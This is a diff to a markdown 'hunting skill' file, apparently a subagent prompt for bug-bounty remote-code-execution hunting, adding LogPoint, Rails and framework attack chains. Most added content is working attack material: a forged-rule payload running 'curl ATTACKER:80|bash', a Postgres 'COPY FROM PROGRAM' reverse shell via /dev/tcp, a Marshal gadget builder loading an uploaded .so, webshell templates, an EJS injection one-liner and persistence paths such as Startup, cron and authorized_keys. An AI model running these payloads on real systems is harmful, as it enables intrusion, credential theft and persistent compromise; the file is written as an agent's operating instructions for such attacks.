@@ -1,5 +1,5 @@
 ---
-description: Hunting skill for rce vulnerabilities. Deserialization RCE (Java WebLogic/JBoss/Liferay/PeopleSoft XMLDecoder and ysoserial gadget chains, .NET ViewState/Telerik/DNN, PHP unserialize GMP/Monolog/Swift, Ruby Marshal Bundler/ActiveStorage/rdoc_options, Python pickle in Django cache), template-engine RCE (Jinja2, Velocity, Smarty {php}, Liquid Drop introspection, Lua/OGNL/SpEL sandbox escapes), command and argument injection (Open3 popen3, git --output= flag injection, GraphicsMagick/ImageMagick -write and MVG/MSL delegates, ImageTragick %pipe%, ExifTool DjVu, curl --engine and MQTT/SFTP, env-var name injection, PHP env-var PHPRC), CMS/framework core injections (Drupal form-API, Struts2 OGNL, Confluence, PrimeFaces EL), file-write webshells (ActiveStorage token forgery, zip-slip, SCORM, cache-path template overwrite), Electron and desktop-client RCE (process_wrap spawn, shell.openExternal, window.open nodeIntegration), known-CVE product chains (php-fpm, Pulse Secure, Log4Shell, Tomcat partial PUT, ingress-nginx path injection, GitHub Actions pull_request_target), and detection/oracle signals (timing probes, error-echo, IPv6 parser differentials, JVM vmoptions persistence). Use when hunting RCE on any target.
+description: Hunting skill for rce vulnerabilities. Deserialization RCE (Java WebLogic/JBoss/Liferay/PeopleSoft XMLDecoder and ysoserial gadget chains, .NET ViewState/Telerik/DNN, PHP unserialize GMP/Monolog/Swift, Ruby Marshal Bundler/ActiveStorage/rdoc_options/SQLite3Adapter→sqlite3-extension chain, unsafe reflection (String#constantize/Module#const_get)→SQLite3::Database extension gadget, Python pickle in Django cache), template-engine RCE (Jinja2, Velocity, Smarty {php}, Liquid Drop introspection, Lua/OGNL/SpEL sandbox escapes), command and argument injection (Open3 popen3, git --output= flag injection, GraphicsMagick/ImageMagick -write and MVG/MSL delegates, ImageTragick %pipe%, ExifTool DjVu, curl --engine and MQTT/SFTP, env-var name injection, PHP env-var PHPRC), CMS/framework core injections (Drupal form-API, Struts2 OGNL, Confluence, PrimeFaces EL), file-write webshells (ActiveStorage token forgery, zip-slip, SCORM, cache-path template overwrite), arbitrary-path writes to autostart/persistence locations (Windows Startup folder, cron, .bashrc, LaunchAgents — parent-dir-must-exist, delayed exec), Electron and desktop-client RCE (process_wrap spawn, shell.openExternal, window.open nodeIntegration), known-CVE product chains (php-fpm, Pulse Secure, Log4Shell, Tomcat partial PUT, ingress-nginx path injection, GitHub Actions pull_request_target), and detection/oracle signals (timing probes, error-echo, IPv6 parser differentials, JVM vmoptions persistence), plus trusted-import validation bypasses (encrypted/signed config exports with static keys, rule-engine eval() with operator-only whitelists, SSRF pivots to localhost-only secret endpoints that mint sessions). Use when hunting RCE on any target.
 mode: subagent
 permission:
   read: allow
@@ -143,6 +143,7 @@ RCE vulnerabilities command the highest payouts in bug bounty programs because t
 - **Cloud-native infrastructure** — exposed Kubernetes API servers, ingress controllers, Apache Flink, Kafka Connect, Jolokia, and misconfigured CI/CD pipelines
 - **Mobile app backends and OAuth flows** — where server-side processing of attacker-controlled data meets execution contexts
 - **Admin/management consoles** — template injection in configuration panels reaches root with a single payload
+- **Encrypted-import / rule-engine chains** — an export→import round-trip that decrypts and persists without re-validating (static AES key = attacker-forges the blob) reaches an `eval()`/rule-engine sink that whitelists only the operator, not the operands → RCE from an authenticated config feature (LogPoint alert-rule PAK, reached after an SSRF→localhost-secret→session-mint pivot)
 - **Desktop/mobile clients** — Electron apps, macOS `.terminal` files, and native apps process attacker-controlled attachments, links, and file names
 
 **Why this class pays most:**
@@ -166,6 +167,7 @@ RCE vulnerabilities command the highest payouts in bug bounty programs because t
 /import?url=
 /render?template=
 /preview?format=
+/render/* /pages/* /docs/* /help/* /content/*   # Rails wildcard *action routes → implicit render (CVE-2014-0130)
 /scriptText              # Jenkins Groovy console
 /_script                 # exposed Groovy script console
 /api/jsonws/invoke       # Liferay deserialization (CVE-2020-7961)
@@ -180,6 +182,10 @@ RCE vulnerabilities command the highest payouts in bug bounty programs because t
 /PSIGW/PeopleSoftServiceListeningConnector  # PeopleSoft XML connector — XXE surface
 /client/index.php        # Ivanti EPM CSA — base64 PHP code-injection cookie (CVE-2021-44529)
 /uploadplugin.action     # Crowd pdkinstall dev-plugin upload
+/config/test/run         # source-config "test" fetcher → URL-concat SSRF (early-query swallow)
+/private/<name>          # host-only internal APIs (secret-key read) reached via SSRF
+/initapp                 # secret+user → session-cookie minting endpoint
+/export + /import (rule/alert/config)  # encrypted round-trip → validation skip on import
 ```
 
 ### Response Headers / Tech Stack Signals
@@ -187,7 +193,7 @@ RCE vulnerabilities command the highest payouts in bug bounty programs because t
 X-Powered-By: Express          # Node.js — npm dependency surface
 X-Powered-By: Phusion Passenger
 Server: nginx (ingress-nginx)  # Kubernetes ingress — path field injection
-X-Runtime: Ruby                # Rails ActiveStorage, RDoc, REXML attack surface
+X-Runtime: Ruby                # Rails constantize reflection, SQLite3 extension gadget, Marshal, REXML attack surface
 Content-Type: application/yaml # YAML parsers (SnakeYAML, Psych) — deserialization
 X-GitHub-Enterprise-Version    # GHAS — nomad template, collectd, syslog-ng injection
 Server: Apache/2.4.49|2.4.50   # path traversal → read or RCE (cgi-bin)
@@ -205,6 +211,9 @@ curl "https://target/vendor/phpunit/phpunit/src/Util/PHP/eval-stdin.php" -d "<?p
 
 # Exposed Portainer — default admin:password docker console
 curl -sk https://target:9000/ | grep -i portainer
+
+# Brakeman (source-available) — unsafe reflection / unsafe deserialisation sinks
+brakeman -q --format json | jq '.warnings[] | select(.check_name|test("UnsafeReflection|UnsafeDeserialization"))'
 ```
 
 ### JavaScript / Frontend Signals
@@ -235,6 +244,7 @@ window.open(features)             // Electron window.open feature-string injecti
 | .NET DNN / Telerik | cookie XML deserialization, RadAsyncUpload |
 | Electron app | nodeIntegration, shell.openExternal, window.open features |
 | `__VIEWSTATE` / cookie marshal | Ruby Marshal / .NET serialization gadget |
+| `params[:type].constantize` / `type=&args[]=` | Unsafe Ruby reflection → `SQLite3::Database` `extensions:` native `.so` load |
 
 ---
 
@@ -271,6 +281,10 @@ window.open(features)             // Electron window.open feature-string injecti
 11. **Probe arg-injection before assuming full shell.** Tools that shell out to CLI binaries (`gm`, `curl`, `git`, `unrar`, `convert`, `ffmpeg`) accept attacker-controlled "options" or "arguments". If shell metacharacters are blocked, inject the binary's OWN flags — `curl -o`, `git --output=`, `gm -write |cmd`, `--engine evil.so`.
 
 12. **Check update/import/package channels for MITM or substitution.** Anything that fetches remote code or config over HTTP (update manifests, bulk imports, git clones, package installs) is an RCE vector if the fetch URL or channel is attacker-influenceable.
+
+13. **Check export→import round-trips for validation asymmetry.** If a feature exports an object (rule, alert, config, report) as an encrypted/signed blob and imports it back, ask: does import re-run the same validators the UI enforces? Encryption creates an illusion of trust — engineers skip integer/type checks on decrypted data. With a static or derivable key (passphrase→MD5, hardcoded constant, zero IV, ECB legacy path), export → decrypt locally → modify the validated field → re-encrypt → import = full validation bypass straight into an eval/exec sink. Also probe "test"/"preview" config endpoints: scheme+host+port+path string concatenation with no allowlist is SSRF, and appending a query string early (`host/?x=`) swallows path/port fragments the runner appends.
+
+14. **Probe Ruby reflection and serialisation entry points.** Any Rails param that looks like a class name (`type`, `class`, `model`, `adapter`) fed to `String#constantize` / `safe_constantize` / `Module#const_get` instantiates arbitrary classes — instantiate `SQLite3::Database` with `{"extensions": ["/proc/self/fd/N"]}` after staging a `.so` via Rack multipart (see payloads). Any `Marshal.load` on request data is the same sink via the `DeprecatedInstanceVariableProxy → SQLite3Adapter.connect!` chain. `params.permit!` + dynamic dispatch is the tell; run `brakeman` when source is available (`check_unsafe_reflection`).
 
 ---
 
@@ -310,6 +324,50 @@ SSI injection occurs when user input is reflected into files parsed by the web s
 {{ with secret "secret/data/prod" }}{{ .Data.password }}{{ end }}
 {{ runscript "id" }}
 ```
+
+### Trusted-Import Validation Bypass → eval/exec Sink (encrypted config round-trip)
+
+#### Rule-engine eval() with operator-only whitelist (LogPoint alert rules)
+```python
+class _Condition:
+    @classmethod
+    def evaluate(cls, left, right, operator):
+        if operator in ('<', '>', '<=', '>=', '==', '!='):
+            return eval(str(left) + str(operator) + str(right))
+# caller passes raw object attributes — the integer-casting getter exists but is NEVER used:
+#   _Alert.is_triggered → _Condition.evaluate(rows_count, self.get("trigger_value"), self.get("condition"))
+# win: persist alert rule with trigger_value = payload, attach an always-matching livesearch,
+#      fire the threshold → engine evaluates the condition → eval(payload)
+```
+
+#### Static-key encrypted rule/config import skips UI validation
+```python
+FLASK_APP_ENCRYPTION_KEY = 'ImmUnEsEcUrIty'                 # static passphrase in code
+ENC_KEY = hashlib.md5(FLASK_APP_ENCRYPTION_KEY.encode()).hexdigest()
+# AES-CFB, IV = 16 zero bytes, 16-byte HMAC checksum, 'v2:' prefix (legacy = ECB, no prefix)
+# attack: export rule via UI → decrypt locally → set
+#   condition_value = 'eval("__import__(\'os\').system(\'curl ATTACKER:80|bash\")")'
+# re-encrypt → import → written to DB WITHOUT the integer validator the UI enforced
+# wrap payload in eval(...) so syntax survives the operator concat around it
+# trigger: attach rule to an always-true livesearch (e.g. GET /robots.txt with Googlebot UA),
+#          send ~100 threshold requests via the app's own HTTP port (it logs its own traffic)
+```
+Pattern: any export→import (encrypted, signed, pickled, base64+HMAC) where import trusts decrypted bytes more than the UI did. Keys to hunt: passphrase→MD5, static AES/Blowfish constants, zero IVs, ECB legacy paths.
+
+#### SSRF pivot to localhost-only secret + session mint (chain entry)
+```bash
+# source-config "test" endpoint concatenates scheme+host+port+path with NO validation:
+#   logpointSiemMachineIp = "127.0.0.1:18000/?x="   # early query swallows appended fragments
+POST /soar/api/v1/soar-sources/config/test/run
+{"sourceConfig":{"uuid":"<from /soar/api/v1/soar-sources/config>",
+ "executionParams":{"logpointSiemMachineIp":"127.0.0.1:18000/?q=",
+   "logpointPrivateApiSchema":"http","logpointPrivateApiPort":"80"}, ...},
+ "timeIntervalMinutes":1}
+# → GET http://127.0.0.1:18000/private/user_access_key returns admin secret_key (host-only API)
+curl -d 'user=admin&secret=<key>&CSRFToken=undefined' https://target/initapp   # → admin session cookie
+# Response echoes request+response = full SSRF read oracle, not blind
+```
+Cross-refs: hunt-ssrf (URL-concat, query-string swallow), hunt-authorization (proxy-prefix exposure + forged S2S token that reaches this endpoint).
 
 ### CMS / Framework Core Injections (new in backfill)
 
@@ -693,6 +751,35 @@ Crafted repo/submodule names containing shell metacharacters execute on the vict
 ```
 Reach the script-manager via an SSRF `form` with `enctype=text/plain` to `http://localhost:<port>/`; port found by SSRF port-scan + debug-log `ECONNREFUSED 127.0.0.1:<port>` (divide-and-conquer).
 
+### Unsafe Reflection (constantize / const_get)
+
+#### Rails `params[:type].constantize.new(*args)` → SQLite3::Database extension gadget
+```bash
+# sink: vuln_params[:type].constantize.new(*vuln_params[:args])  (also safe_constantize / const_get / qualified_const_get)
+# needs params.permit! (or equivalent) so :type and :args survive strong params
+# stage the payload first — no upload feature needed (Rack parses multipart on ANY route, even 404):
+gcc -shared -fPIC -o payload.so poc.c        # sqlite3_extension_init → system("confirm-marker")
+curl -F file=@payload.so http://target/nonexistent
+# → /tmp/RackMultipart<ts>-<rand6>.so (extension user-controlled); fd symlink /proc/self/fd/13
+curl -H 'Content-Type: application/json' \
+  -d '{"type":"SQLite3::Database","args":["/tmp/r.db",{"extensions":["/proc/self/fd/13"]}]}' \
+  http://target/reflection
+# sqlite3 gem ships by default on minimal Rails; :extensions requires sqlite3 v2.4.0+
+# historic Logger gadget (Kernel#open "|cmd") is dead since 2017 — survey constructors instead
+```
+
+#### Reflection gadget survey (constructor side effects — semgrep found 1000+ candidate sinks)
+| Class | Constructor effect | PoC |
+|---|---|---|
+| `SQLite3::Database` | loads extension `.so` → **RCE** | `new('/tmp/r.db', extensions: ['/proc/self/fd/13'])` |
+| `RDoc::RI::Driver` | `extra_doc_dirs` → `cache.ri` `Marshal.load` | needs dir named `cache.ri` — Rack tempfiles never match (filename uncontrolled) |
+| `Logger` | arbitrary file create (content uncontrolled; `\|cmd` dead since 2017) | `Logger.new('create/file.txt')` |
+| `Gem::ConfigFile` | `--debug` → `$DEBUG=true` | `new(['--debug'])` |
+| `TCPSocket` / `TCPServer` | open-port oracle via exception behavior | `TCPSocket.new('127.0.0.1', 1337)` |
+| `ActiveRecord::ConnectionAdapters::SQLite3Adapter` | creates arbitrary folder | `new({database: 'created/anything'})` |
+| `ActiveSupport::ConfigurationFile` | arbitrary file read if result rendered | `new('/etc/passwd').to_json` |
+| `ENV` | env-var leak if result rendered | `'ENV'.constantize.to_json` |
+
 ### Deserialization RCE
 
 #### WebLogic XMLDecoder — sleep-based detection (CVE-2017-10271)
@@ -816,6 +903,27 @@ Forge a valid blob token (token + key control) → arbitrary file write with ERB
 ```
 Cookie name regex must allow `-`. Any leaked Rails `secret_key_base` → full CookieStore Marshal RCE.
 
+#### Marshal: DeprecatedInstanceVariableProxy → SQLite3Adapter.connect! → SQLite3 extension RCE
+```ruby
+# chain — sqlite3 + activerecord + activesupport are ALL default on minimal Rails:
+#   DeprecatedInstanceVariableProxy(@instance=SQLite3Adapter, @method=:connect!, @deprecator=Deprecation.new)
+#   → SQLite3Adapter#connect → SQLite3::Database.new(config[:database], config)
+#   → config[:extensions] = ['/proc/self/fd/<fd>'] → attacker .so executed
+# @deprecator ivar REQUIRED (post-2013 hardening of the 2013-era gadget, CVE-2013-0156 lineage)
+adptr = ActiveRecord::ConnectionAdapters::SQLite3Adapter.allocate
+adptr.instance_variable_set('@connection_parameters', {database: '/tmp/r.db', extensions: ['/proc/self/fd/13']})
+adptr.instance_variable_set('@config', {connection_retries: 1, database: ':memory:'})
+adptr.instance_variable_set('@lock', ActiveSupport::Concurrency::NullLock)
+depr = ActiveSupport::Deprecation::DeprecatedInstanceVariableProxy.allocate
+depr.instance_variable_set :@instance, adptr
+depr.instance_variable_set :@method, :connect!
+depr.instance_variable_set :@var, '@connect!'
+depr.instance_variable_set :@deprecator, ActiveSupport::Deprecation.new
+payload = Base64.encode64(Marshal.dump(depr)).gsub("\n", '')
+# surface: ANY Marshal.load on request data (cookie store, import param, API body, session)
+```
+Stage the `.so` exactly as in the reflection payload (Rack tempfile + fd symlink) — the two sinks share one write primitive.
+
 #### Django cache backends (DatabaseCache/Redis) unpickle → RCE
 ```
 UPDATE my_cache_table SET value='gASVHgAAAAAAAACMAm9zlIwGc3lzdGVtlJOUjAZ3aG9hbWmUhZRSlC4='
@@ -902,6 +1010,42 @@ Unauthenticated plugin upload → arbitrary jar loaded → servlet RCE.
 
 ### File-Write → Webshell Patterns
 
+#### Framework template/view-resolution write → RCE (convention-over-configuration)
+
+Framework-level file resolution (implicit render, view-engine search patterns, Zeitwerk auto-loading) maps route params / view names onto filesystem paths using the framework's OWN file ops — which bypass web-server path filters (lineage: hunt-aspnet Phase 8 Razor search-pattern; this is the multi-language continuation).
+
+**Rails — wildcard `*action` + implicit render (CVE-2014-0130):**
+```bash
+# VULNERABLE: get '/render/*action', controller: 'pages'  — PagesController has no methods, relies on implicit render
+# read: the action name flows un-sanitized into app/views/pages/<action>
+curl --path-as-is "https://target/pages/../../../../etc/passwd"           # → app/views/pages/../../../../etc/passwd
+curl --path-as-is "https://target/help/../../../../config/database.yml"   # → config/database.yml (DB creds)
+# RCE chain — write ERB ANYWHERE (public/uploads/, /tmp/), trigger through the wildcard route:
+#   payload file: <%= `#{params[:cmd]}` %>   (or <%= system(params[:cmd]) if params[:cmd] %>)
+#   .erb extension REQUIRED for reliable template treatment (evil.html is NOT processed as ERB)
+curl --path-as-is "https://target/render/../../public/uploads/evil?cmd=id"
+# Zeitwerk autoload — write app/controllers/backdoor_controller.rb (class with
+#   skip_before_action :verify_authenticity_token; def shell; render plain: `#{params[:cmd]}`; end)
+#   + an existing route (explicit get '/backdoor/shell' OR wildcard get '/:controller/:action/:id'):
+curl --path-as-is "https://target/backdoor/shell?cmd=whoami"
+curl --path-as-is "https://target/admin%2Fevil_controller/backdoor?cmd=whoami"   # wildcard-controller + %2F
+# NO wildcard: write to the EXACT expected path — app/views/users/profile.html.erb for
+#   get '/users/profile' → poisoned template executes on next request; modifying an EXISTING
+#   template (append <%= system(params[:cmd]) if params[:cmd] %>) works without creating new files
+```
+
+**Node/Express — render-options injection, NO file write needed:**
+```bash
+# vulnerable: app.get('/render/:page', (req,res)=>res.render(req.params.page, req.query))  — query string = EJS options
+curl -i "https://target/profile?settings[view%20options][outputFunctionName]=x;process.mainModule.require('child_process').execSync('id');//"
+# CVE-2022-29078 (EJS) / CVE-2022-25967 (Eta) lineage; sibling form: res.render(req.params.view, req.query)
+# try THIS before any file write — Express ranks #1 for effort in the cross-framework table (easiest RCE)
+```
+
+**Other frameworks (write → render):** PHP/Laravel `Route::get('/page/{name}', fn($n)=>view($n))` → `GET /page/../../../../config/app` (sink tells: `View [...] not found` / `Illuminate\View\ViewException`); write `resources/views/backdoor.blade.php` (`@php system($_GET['cmd']); @endphp`) → `GET /page/backdoor?cmd=id`. Python — dynamic `render(request, template_name)` / `render_template(template)` traversal reads `../../../../etc/passwd`; RCE = write `{app}/__init__.py` (`import os; os.system(...)`) triggered by module import (debug mode auto-reloads → immediate; production waits for restart). Go — `template.Must(template.New("page").Parse(c.Query("content")))` is SSTI; text/template is sandboxed so aim for file read (`{{ $x:=.Echo.Filesystem.Open "/etc/passwd" }}{{ .Stream 200 "text/plain" $x }}`), RCE extremely difficult without custom functions.
+
+**Attacker pitfalls:** wrong extension (Rails needs `.erb` not `.html`; Laravel `.blade.php` not `.php`; Express `.ejs`/`.hbs` not `.js`); wrong path (`public/`, `static/`, `~/Content/` are static — no execution; real targets are `app/views/`, `resources/views/`, `~/Views/`, `{app}/__init__.py`); auto-reload (Flask/Django debug executes on save; Rails dev Zeitwerk reloads code and templates always reload; Rails prod `eager_load = true` means no autoload → exact paths only).
+
 #### actionpack-page_caching cache_path traversal → ERB overwrite
 ```
 curl "http://localhost:3000/books/1%2f%2e%2e%2f%2e%2e%2f%2e%2e%2fapp%2fviews%2fbooks%2fshow%2etext%2eerb?format=text"
@@ -964,6 +1108,20 @@ POST /nexus/service/local/repositories
 # then POST /nexus/service/local/artifact/maven/content with g=Programs a=Startup v=. e=exe file=calc.exe
 ```
 `overrideLocalStorageUrl` redirects artifact storage to an arbitrary local path — write `calc.exe` into the Windows Startup folder → SYSTEM RCE on next login.
+
+#### Arbitrary-path write → autostart/persistence targets (delayed RCE, no direct exec sink needed)
+```bash
+# write primitive: filename from client/page metadata (accept attr, Content-Disposition, form value) or a
+#   traversal-capable upload filename — resolved under a root with NO basename(); PARENT DIR MUST EXIST
+# Windows: %APPDATA%\Microsoft\Windows\Start Menu\Programs\Startup\entry.bat|.vbs|.lnk
+# Linux:   ~/.bashrc / ~/.profile (next shell); /etc/cron.d/<f> (minute tick);
+#          ~/.config/systemd/user/<u>.service (+ systemctl --user daemon-reload enable);
+#          ~/.ssh/authorized_keys; ~/.config/autostart/*.desktop; /etc/ld.so.preload (perm)
+# macOS:   ~/Library/LaunchAgents/*.plist (loads at next login)
+# trigger is DELAYED — prove the write by read-back of path+content, then document the exec trigger
+# (re-login / shell / cron tick). Any consumer that materializes page/form file metadata locally —
+# crawlers, importers, headless form fillers — is this write primitive (H1 #3712279 Burp crawl).
+```
 
 #### Concrete5 log-file → .php webshell via parameter omission
 ```
@@ -1343,7 +1501,7 @@ Internal packages published to private registries without locking the public reg
 Developers use `YAML.load()` without safe loaders, `new Yaml()` (SnakeYAML) without type restrictions, Marshal.load on remote data, or expose Java serialized-object endpoints. Ruby's `YAML.load`, Ruby Marshal, PHP `unserialize`, and Java's SnakeYAML all support arbitrary object instantiation by default. **Surfaces beyond web handlers:** pre-2016 **Jenkins deserialization listener** (FoxGlove/CommonCollections on the CLI/API listener, `ci.owncloud.com` — same family as WebLogic/JBoss), and **Hyperledger Fabric SDK chaincode-config YAML** parsed at client build time (`NetworkConfig`, `ChaincodeCollectionConfiguration`, endorsement-policy files) — SnakeYAML gadgets there run on the developer/client machine (#98559, #801370).
 
 **5. Path traversal in file operation chains**
-Filenames accepted from user input are used in filesystem operations without normalization. Rails ActiveStorage, file upload handlers, rdoc generators, zip extractors, and package registries (GitLab Maven) trust the `filename`/`name`/path parameter. Sometimes the file OP is a write (zip-slip, active_storage) and sometimes a copy that skips filters (federated share copy).
+Filenames accepted from user input are used in filesystem operations without normalization. Rails ActiveStorage, file upload handlers, rdoc generators, zip extractors, and package registries (GitLab Maven) trust the `filename`/`name`/path parameter. Sometimes the file OP is a write (zip-slip, active_storage) and sometimes a copy that skips filters (federated share copy). When the escaped write has a pre-existing parent and attacker-controlled text content, an autostart destination (Windows Startup folder, `cron.d`, `.bashrc`, LaunchAgents, `ld.so.preload`) makes it delayed RCE (H1 #3712279) — judge severity by the reachable write target, not by the absence of an immediate exec sink.
 
 **6. Assuming low-privilege roles can't reach execution contexts**
 The GHES management console granted "Editor" roles access to configuration fields that touched shell execution. Developers assumed privilege boundaries existed at a higher architectural level.
@@ -1371,6 +1529,18 @@ Tools that generate executable code from user input (copy-as-code, cURL converte
 
 **14. URI-scheme / desktop-handler parameter abuse**
 Desktop apps register custom URI schemes (WinSCP, Qt `openUrl`, `.desktop`/mailto handlers, crash handlers). The scheme handler parses attacker-supplied URI parameters into commands or file operations with no boundary — no shell metacharacters needed.
+
+**15. Validation-before-encrypt / trust-after-decrypt asymmetry**
+Export features encrypt an object so it can be moved between instances; import decrypts and persists without re-running the validators the UI applies. When the key is static or derivable (hardcoded passphrase, passphrase→MD5, zero IV, ECB legacy path), the attacker forges the blob and lands values (condition fields, script bodies) that the interactive path would never accept — straight into an eval/exec sink.
+
+**16. eval()/exec() with allowlist on the operator but not the operands**
+Rule engines that `eval(str(left)+str(operator)+str(right))` after checking `operator in ('<','>','<=','>=','==','!=')` still evaluate attacker strings as Python/JS — and the safe integer-casting getter for the operand exists but is never called. Whitelisting the operator is not input validation; cast/validate every operand, or replace eval with a numeric comparator.
+
+**17. String-concatenated internal URLs (scheme+host+port+path) with no allowlist**
+"Test connection"/"preview" features that build a fetch URL by concatenation are SSRF by design once any segment is attacker-controlled; appending a query string early (`host/?q=`) neutralizes fragments the runner tacks on, and host-only endpoints (secret readers, session minters) become reachable from the forged request — the pivot that carries an auth chain into RCE.
+
+**18. Unsafe reflection plus default gems as constructors**
+`String#constantize` / `Module#const_get` on request params instantiates ANY class, and default-installed gems expose execution constructors (`SQLite3::Database` `:extensions` loads an arbitrary `.so`; `RDoc::RI::Driver` `cache.ri` `Marshal.load`). The `Logger`/`Kernel#open` patch removed exactly ONE gadget — a constructor survey found 1000+ candidate sinks. The same `SQLite3::Database` load is reachable from `Marshal.load` via `DeprecatedInstanceVariableProxy → SQLite3Adapter.connect!` (`@deprecator` ivar required). Fix: allowlist class names before `constantize`, never `Marshal.load` request data, treat every default gem constructor as reachable code.
 
 ---
 
@@ -1473,6 +1643,25 @@ __import__('subprocess').Popen('id', shell=True)
 # ASCII file parsed as MVG with image over delegate backticks
 ```
 
+### Bypass: UI type validation (integer/enum) on config fields → export-encrypt-edit-import
+```
+# UI refuses non-integer condition values → use the Export button instead:
+# export (encrypted blob) → decrypt locally (static key / passphrase→MD5 / zero IV)
+# → set field to eval("...") / command string → re-encrypt → import
+# import writes decrypted data to DB WITHOUT the validator → eval/exec sink
+# also: SSRF "test" URL fields — append ?q= early so appended path/port fragments
+# become query, not host/path (127.0.0.1:18000/?q= → all suffix = query)
+```
+
+### Bypass: Logger/Kernel#open patched — survey default-gem constructors instead
+```
+# pre-2017: type=Logger&args[]=|curl%20attacker   (Kernel#open('|cmd') RCE) — patched to File.open
+# modern gadget: SQLite3::Database extensions (default gem), RDoc extra_doc_dirs, ENV/ConfigurationFile leaks
+# write half needs no upload feature: Rack parses multipart on ANY POST → /tmp/RackMultipart* even on 404 routes
+# filename uncontrolled (fixed prefix + 6-char rand) → use the /proc/self/fd/N symlink, never guess the name
+# Marshal variant: DeprecatedInstanceVariableProxy→SQLite3Adapter.connect! reaches the same extension load
+```
+
 ---
 
 ## Gate 0 Validation
@@ -1489,6 +1678,8 @@ Articulate the concrete impact: source code exfiltration, credential theft (data
 Write the reproduction steps before submitting. If you need more than: (a) a Burp request, (b) a payload file, and (c) a listener — simplify it. If reproduction requires a specific race condition, timing, or ephemeral state, document the exact conditions. Triagers who can't reproduce in one attempt will downgrade or close the report.
 
 **4. Arg-injection vs full-shell severity.** If you only achieved argument injection (a CLI flag, no shell), state the exact reachable commands and files — `git --output=` overwrite of `authorized_keys` is Critical; `--engine` .so load is Critical; an arg-injection that only reads files is High. Do not inflate.
+
+**5. Persistence writes count as RCE — when triggered.** An arbitrary-path write landing in an autostart/exec-search location with attacker-controlled content is code execution on a delay (next login, next shell, cron tick). Log it as RCE only with (a) read-back proof of the written path + content and (b) a documented trigger; without the trigger it is a High file-write, not Critical.
 
 ---
 
@@ -1508,6 +1699,14 @@ An admin could set the SMTP password; a CRLF in the value wrote a new `[plugin.g
 
 **Scenario E: Git `--output=` Flag Injection → SSH Authorized-Keys (GitLab)**
 A `ref` starting with `--` was injected into a server-side `git log`; `--output=/var/opt/gitlab/.ssh/authorized_keys` wrote an attacker SSH key into the authorized_keys file, giving passwordless SSH as the gitlab user — then pivoting to RCE via the same key's shell. Impact: SSH access to the host and every repository it serves.
+
+**Scenario F: Six Harmless Bugs + One Export Button → Pre-Auth RCE (LogPoint SIEM/SOAR)**
+An edge-proxy prefix rewrite exposed internal service routes; a hard-coded service-to-service JWT secret forged admin tokens for the whole Java microservice plane; the leaked API key on its near-twin endpoint revealed the bundled hidden internal superuser; a source-config "test" SSRF (string-concat URL, early-query swallow) reached a localhost-only API that returns the Python backend admin's secret_key; `POST /initapp` with that secret minted an admin session; the rule engine's `eval(str(left)+op+str(right))` was gated only by an integer validator in the UI — bypassed by exporting the alert rule, re-encrypting it with the static AES key (passphrase→MD5, zero IV) carrying `condition_value=eval("...")`, and importing it back; an always-matching livesearch triggered the eval → pre-auth RCE. Impact: full appliance compromise of a security product from six "harmless" bugs (CVE-2024-48950/48951/48952 family).
+
+**Scenario G: Unvalidated constantize on a Rails API → RCE via the default sqlite3 gem (elttam pattern)**
+A `POST /reflection` handler evaluated `params[:type].constantize.new(*params[:args])`. The attacker uploaded a malicious `payload.so` as a multipart file — no upload feature exists; Rack writes `/tmp/RackMultipart…so` on ANY route, even 404s — read the process's fd symlink (`/proc/self/fd/13`), then instantiated `SQLite3::Database` with `extensions: ['/proc/self/fd/13']` to execute it. Feeding the same `.so` through `Marshal.load` via `DeprecatedInstanceVariableProxy → SQLite3Adapter.connect!` reproduced RCE with no reflection sink at all. Impact: stock Rails installs (sqlite3 + activerecord + activesupport are default) reach full RCE from any user-input reflection or `Marshal.load` — zero custom gadget code.
+
+**Scenario H: Attacker Website → the Tool Writes a `.bat` Into the Startup Folder (H1 #3712279, Burp Suite).** A page served to Burp's browser-powered crawler presented `<input type="file">` whose `accept` token carried traversal (`./../../../../…/Start Menu/Programs/Startup/burp_calc.bat`) and whose `value` supplied the payload body. The crawler built a local upload file from those page-controlled attributes and resolved the filename under a temp dir without sanitization — writing a `.bat` that executed at the user's next login. Impact: any website reached through the scanner → delayed code execution on the analyst's machine; the vendor's bounty guidelines rate "a website accessed through Burp Suite can make Burp execute arbitrary code" as High. Lesson: a write that looks harmless (existing parent, plain-text content) is RCE when the destination is an autostart path — and page/form metadata is an untrusted filename source everywhere a tool or app materializes it.
 
 ---
 
@@ -1530,6 +1729,7 @@ RCE in 2020-2026 rarely arrives at a single sink. Every modern RCE is composed o
 - **C.** Stack a query: `'; COPY users FROM PROGRAM 'curl http://attacker/x.sh | bash'; --` → Postgres shells out to `/bin/sh -c <attacker command>` → RCE as `postgres` user.
 - **Impact:** RCE as the database user, which on managed Postgres frequently has IAM credentials and direct access to other AWS resources.
 - **Real shape:** Multiple H1 disclosures 2020-2024 across SaaS apps backed by Postgres. Cross-refs `hunt-sqli` Disclosed Report Citation #12 and root cause discussion of `FILE`/`xp_cmdshell` privileges.
+- **Amplifier (PostHog / ZDI-25-099, Mehmet Ince):** SSRF lands on the internal ClickHouse HTTP API (8123, GET=query results, no auth); the `postgresql()` table function's wrong-dialect escaping bug (MySQL `\'` vs PG `''`) yields SQLi from a GET; `;END;` + dollar-quoting `$$` smuggle `COPY cmd_exec FROM PROGRAM $$bash -i >& /dev/tcp/IP/PORT 0>&1$$` past the broken escaper → reverse shell as postgres. Full mechanics in `hunt-sqli` Cross-Engine section. Static docker-internal hostname + default creds (`db:5432`, posthog/posthog) make the second hop trivial.
 
 ### Chain 3 — Image Upload + Path Traversal in Filename + Misconfigured MIME Serving → Webshell
 
@@ -1553,7 +1753,7 @@ RCE in 2020-2026 rarely arrives at a single sink. Every modern RCE is composed o
 - **B.** Recover the `<machineKey>` validationKey — via config leak (`/web.config` accessible), via subdomain takeover of a sibling app sharing the key, or via the CVE-2025-53771 ToolShell exploit chain that exfils the key on Subscription Edition.
 - **C.** Forge a ViewState using `ysoserial.net --plugin=ViewState --validationkey=<key>` with a `TypeConfuseDelegate` / `WindowsIdentity` payload. Submit to the endpoint. ASP.NET deserialises into a method-call gadget chain ending in `Process.Start` → RCE as the worker-process identity.
 - **Impact:** Full RCE on the IIS web front-end with whatever the AppPool identity grants — often `NETWORK SERVICE` (with SharePoint farm-account access) or higher.
-- **Real shape:** CVE-2025-53770 / 53771 ToolShell (July 2025 emergency advisory); SP2013 unpatched-by-EoL exposure. Cross-refs `hunt-sharepoint` ToolShell precondition chain and `hunt-aspnet` ViewState dual-parser anti-pattern.
